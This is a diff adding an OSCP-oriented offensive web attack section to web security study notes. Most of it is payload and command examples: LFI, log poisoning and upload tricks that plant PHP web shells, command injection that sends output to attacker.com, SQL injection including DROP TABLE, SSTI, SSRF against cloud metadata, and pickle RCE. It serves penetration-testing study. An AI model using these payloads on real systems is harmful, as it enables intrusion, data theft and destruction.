@@ -132,6 +132,204 @@ flowchart LR
 
 ---
 
+## 5.6 — Offensive Web Attacks (OSCP-Relevant)
+
+> This section covers the **attacker's perspective** on web application vulnerabilities. These techniques are essential for penetration testing and the OSCP exam.
+
+### Directory Traversal & File Inclusion
+
+```mermaid
+flowchart LR
+    A[Attacker] -->|"../../etc/passwd"| B[Web Server]
+    B --> C{Input Sanitised?}
+    C -->|No| D[File Contents Returned]
+    C -->|Yes| E[403 Forbidden]
+    
+    style D fill:#e74c3c,color:#fff
+    style E fill:#27ae60,color:#fff
+```
+
+**Local File Inclusion (LFI):**
+
+```bash
+# Basic LFI — read system files via a vulnerable parameter
+curl "http://target/page.php?file=../../../../etc/passwd"
+
+# Null byte bypass (PHP < 5.3.4)
+curl "http://target/page.php?file=../../../../etc/passwd%00"
+
+# PHP filter wrapper — read source code as base64
+curl "http://target/page.php?file=php://filter/convert.base64-encode/resource=config.php"
+echo "PD9waHAg..." | base64 -d   # Reveals PHP source code
+
+# PHP data wrapper — execute arbitrary PHP
+curl "http://target/page.php?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7Pz4="
+
+# Log poisoning → LFI to RCE
+# Step 1: Inject PHP into access log via User-Agent
+curl -A "<?php system(\$_GET['cmd']); ?>" "http://target/"
+# Step 2: Include the log file
+curl "http://target/page.php?file=/var/log/apache2/access.log&cmd=id"
+```
+
+**Remote File Inclusion (RFI):**
+
+```bash
+# Only works if allow_url_include = On (rare but critical when found)
+curl "http://target/page.php?file=http://attacker.com/shell.txt"
+```
+
+| Technique | Vector | Prerequisite | Impact |
+|-----------|--------|:------------:|--------|
+| Directory traversal | Path manipulation | None | Read arbitrary files |
+| LFI | Include local files | `include()` on user input | Read files, possible RCE |
+| LFI → RCE (log poisoning) | Inject PHP into logs | LFI + writable log | Full RCE |
+| LFI → RCE (PHP wrappers) | `php://input`, `data://` | LFI + wrappers enabled | Full RCE |
+| RFI | Include remote files | `allow_url_include=On` | Full RCE |
+
+### OS Command Injection
+
+```bash
+# Basic injection — ping with chained command
+curl "http://target/lookup.php?ip=127.0.0.1;id"
+curl "http://target/lookup.php?ip=127.0.0.1|whoami"
+curl "http://target/lookup.php?ip=127.0.0.1%0aid"      # Newline injection
+
+# Blind command injection — no output returned
+# Time-based detection
+curl "http://target/lookup.php?ip=127.0.0.1;sleep+5"    # Observe 5s delay
+
+# Out-of-band exfiltration
+curl "http://target/lookup.php?ip=127.0.0.1;curl+http://attacker.com/$(whoami)"
+curl "http://target/lookup.php?ip=127.0.0.1;nslookup+$(whoami).attacker.com"
+```
+
+**Injection operators:**
+
+| Operator | Behaviour | Example |
+|----------|-----------|---------|
+| `;` | Sequential execution | `127.0.0.1;id` |
+| `\|` | Pipe output | `127.0.0.1\|id` |
+| `\|\|` | Execute if first fails | `invalid\|\|id` |
+| `&&` | Execute if first succeeds | `127.0.0.1&&id` |
+| `` ` `` | Command substitution | `` 127.0.0.1`id` `` |
+| `$()` | Command substitution | `127.0.0.1$(id)` |
+| `%0a` | Newline | `127.0.0.1%0aid` |
+
+### SQL Injection — Advanced Techniques
+
+```sql
+-- UNION-based: determine column count
+' ORDER BY 1-- -
+' ORDER BY 2-- -
+' ORDER BY 3-- -    ← errors here = 2 columns
+
+-- UNION: extract data
+' UNION SELECT username, password FROM users-- -
+
+-- Blind Boolean-based
+' AND (SELECT SUBSTRING(username,1,1) FROM users LIMIT 1)='a'-- -
+
+-- Blind Time-based
+' AND IF(SUBSTRING(database(),1,1)='a', SLEEP(5), 0)-- -
+
+-- Second-order SQLi: inject payload that's stored, then triggered later
+-- Registration: username = admin'-- -
+-- Later query: SELECT * FROM users WHERE username='admin'-- -'
+
+-- Stacked queries (if supported — MySQL requires special config)
+'; DROP TABLE users;-- -
+
+-- SQLi to RCE (MySQL with FILE privilege)
+' UNION SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE '/var/www/html/shell.php'-- -
+```
+
+### File Upload Attacks
+
+```bash
+# Bypass extension blacklist
+shell.php.jpg                    # Double extension
+shell.pHp                       # Case variation
+shell.php%00.jpg                # Null byte (older systems)
+shell.php\x00.jpg               # Null byte (binary)
+shell.phtml                     # Alternative PHP extension
+shell.php5                      # PHP5 extension
+
+# Bypass Content-Type check
+curl -F "file=@shell.php;type=image/jpeg" http://target/upload
+
+# Bypass magic bytes check — prepend PNG header to PHP file
+printf '\x89PNG\r\n\x1a\n' > shell.php.png
+echo '<?php system($_GET["cmd"]); ?>' >> shell.php.png
+
+# After upload: access web shell
+curl "http://target/uploads/shell.php?cmd=id"
+```
+
+### Server-Side Template Injection (SSTI)
+
+```python
+# Detection — inject mathematical expression
+{{7*7}}          # Returns 49 = Jinja2, Twig
+${7*7}           # Returns 49 = FreeMarker, Mako
+<%= 7*7 %>       # Returns 49 = ERB (Ruby)
+#{7*7}           # Returns 49 = Java EL
+
+# Exploitation — Jinja2 (Python)
+# Read /etc/passwd
+{{ ''.__class__.__mro__[1].__subclasses__()[407]('/etc/passwd').read() }}
+
+# RCE via Jinja2
+{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+
+# Exploitation — Twig (PHP)
+{{['id']|filter('system')}}
+```
+
+### Server-Side Request Forgery (SSRF)
+
+```bash
+# Basic SSRF — access internal services
+curl "http://target/fetch?url=http://127.0.0.1:8080/admin"
+
+# Access cloud metadata (AWS)
+curl "http://target/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+
+# SSRF with protocol smuggling
+curl "http://target/fetch?url=file:///etc/passwd"
+curl "http://target/fetch?url=gopher://127.0.0.1:6379/_SET+pwned+true"
+
+# Bypasses
+http://127.1/               # Shortened localhost
+http://0x7f000001/          # Hex IP
+http://2130706433/          # Decimal IP
+http://[::1]/               # IPv6 localhost
+http://target@127.0.0.1/    # URL with username
+```
+
+### Insecure Deserialisation
+
+```python
+# Python pickle RCE
+import pickle, base64, os
+
+class Exploit:
+    def __reduce__(self):
+        return (os.system, ('id',))
+
+payload = base64.b64encode(pickle.dumps(Exploit())).decode()
+print(payload)
+# Send payload to endpoint that deserialises user input
+```
+
+```java
+// Java deserialisation — use ysoserial to generate payloads
+// java -jar ysoserial.jar CommonsCollections1 "id" > payload.bin
+// Then send payload.bin to vulnerable endpoint
+```
+
+---
+
 ## Examples
 
 | File | Description |
@@ -139,6 +337,7 @@ flowchart LR
 | [vulnerable-app-analysis.md](examples/vulnerable-app-analysis.md) | Analyze vulnerabilities in a sample web application |
 | [secure-api-example.yaml](examples/secure-api-example.yaml) | OpenAPI spec with security best practices |
 | [input-validation-patterns.md](examples/input-validation-patterns.md) | Input validation patterns for common data types |
+| [web-attack-techniques.md](examples/web-attack-techniques.md) | OSCP-focused offensive web attack cheat sheet |
 
 ---
 
